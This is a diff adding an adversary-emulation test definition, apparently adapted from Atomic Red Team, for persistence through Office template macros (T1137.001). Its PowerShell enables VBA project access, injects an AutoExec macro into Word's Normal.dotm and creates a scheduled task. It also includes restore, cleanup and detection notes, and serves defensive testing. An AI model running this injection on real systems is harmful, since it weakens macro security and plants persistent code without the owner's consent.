@@ -1,0 +1,115 @@
+attack_technique: T1137.001
+display_name: 'Office Application Startup: Office Template Macros'
+tactics:
+  - persistence
+description: Adversaries add macros to Office's global templates (Normal.dotm, Personal.xlsb) so their code runs
+  every time the application starts.
+defenses:
+  - Blocking macros from running in templates outside trusted locations.
+  - Monitoring writes to Normal.dotm and AccessVBOM changes.
+tests:
+  - id: c4561e49-ae73-4179-b2c2-3848af648fab
+    name: AutoExec macro injected into Word's Normal.dotm
+    description: Turns on 'Trust access to the VBA project object model', opens Word through COM, adds an AutoExec
+      macro to Normal.dotm, runs it and saves the template; the macro creates a scheduled task that opens the calculator
+      daily at 20:04.
+    source:
+      type: art
+      art_guid: 940db09e-80b6-4dd0-8d4d-7764f89b47a8
+      art_name: Injecting a Macro into the Word Normal.dotm Template for Persistence via PowerShell
+      changes: Normal.dotm is backed up to the test's own folder and restored byte for byte (ART keeps its copy beside
+        the template and fails if there is no Normal.dotm yet); the runner saves AccessVBOM and puts it back exactly
+        (ART uses flag files in the Templates folder); the task has a SimTest name and runs only if no task with it
+        exists; runs only when Word is closed; success checks the task was created; cleanup deletes the task, restores
+        the template and stops the Word the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      task_name:
+        description: Name of the scheduled task the macro creates.
+        type: string
+        default: SimTest-OpenCalcTask
+    dependencies:
+      - check: |-
+          if (Get-Process -Name winword -ErrorAction SilentlyContinue) { exit 1 }
+          schtasks /query /tn "#{task_name}" 2>$null | Out-Null
+          if ($LASTEXITCODE -eq 0) { exit 1 }
+          if (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\Winword.exe" -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Word is installed and closed, and no task with the name exists
+    registry:
+      - key: HKCU\Software\Microsoft\Office\16.0\Word\Security
+        value: AccessVBOM
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1137.001"
+        New-Item -ItemType Directory $d -Force | Out-Null
+        if (Test-Path "$env:APPDATA\Microsoft\Templates\Normal.dotm") { Copy-Item "$env:APPDATA\Microsoft\Templates\Normal.dotm" "$d\Normal.dotm.bak" -Force } else { Set-Content "$d\none" "" }
+        Get-Process -Name 'winword' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1137.001-word.txt"
+        New-Item -Path "HKCU:\Software\Microsoft\Office\16.0\Word\Security" -Force | Out-Null
+        New-ItemProperty -Path "HKCU:\Software\Microsoft\Office\16.0\Word\Security" -Name AccessVBOM -Value 1 -PropertyType DWORD -Force | Out-Null
+        $vbaCode = @'
+        Sub AutoExec()
+          Dim applicationPath As String
+          Dim taskName As String
+          Dim runTime As String
+          Dim schTasksCmd As String
+          applicationPath = "C:\Windows\System32\calc.exe"
+          taskName = "#{task_name}"
+          runTime = "20:04"
+          schTasksCmd = "schtasks /create /tn """ & taskName & """ /tr """ & applicationPath & """ /sc daily /st " & runTime & " /f"
+          Shell "cmd.exe /c " & schTasksCmd, vbNormalFocus
+        End Sub
+        '@
+        $word = New-Object -ComObject Word.Application
+        $word.Visible = $false
+        $template = $word.NormalTemplate
+        $module = $template.VBProject.VBComponents.Add(1)
+        $module.CodeModule.AddFromString($vbaCode)
+        $word.Run("AutoExec")
+        $template.Save()
+        $word.Quit()
+        [void][Runtime.InteropServices.Marshal]::ReleaseComObject($word)
+        Start-Sleep -Seconds 3
+        schtasks /query /tn "#{task_name}" | Out-Null
+        if ($LASTEXITCODE -ne 0) { Write-Error "the macro did not create the task"; exit 1 }
+        Write-Output "AutoExec macro added to Normal.dotm and task #{task_name} created"
+        exit 0
+      timeout_seconds: 300
+    success_criteria: The macro runs and creates the scheduled task, and Normal.dotm is saved with it.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1137.001-word.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'winword' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        schtasks /delete /tn "#{task_name}" /f 2>$null | Out-Null
+        $d = "$env:TEMP\simtest-T1137.001"
+        if (Test-Path "$d\Normal.dotm.bak") { Copy-Item "$d\Normal.dotm.bak" "$env:APPDATA\Microsoft\Templates\Normal.dotm" -Force; if ((Get-FileHash "$d\Normal.dotm.bak").Hash -eq (Get-FileHash "$env:APPDATA\Microsoft\Templates\Normal.dotm").Hash) { Remove-Item $d -Recurse -Force } }
+        elseif (Test-Path "$d\none") { Remove-Item "$env:APPDATA\Microsoft\Templates\Normal.dotm" -Force -ErrorAction SilentlyContinue; Remove-Item $d -Recurse -Force }
+      verify: |
+        schtasks /query /tn "#{task_name}" 2>$null | Out-Null
+        if ($LASTEXITCODE -eq 0) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1137.001") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1137.001-word.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1137.001-word.txt")
+        if (@(Get-Process -Name 'winword' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1137.001-word.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Writes to Normal.dotm by Word started through COM (winword.exe -Embedding), AccessVBOM set to 1, and
+        schtasks.exe started by winword.exe.
+      false_positives: Users edit Normal.dotm through Word's UI; macro modules added programmatically and Word spawning
+        schtasks are not normal.
+    references:
+      - https://attack.mitre.org/techniques/T1137/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1137.001/T1137.001.yaml
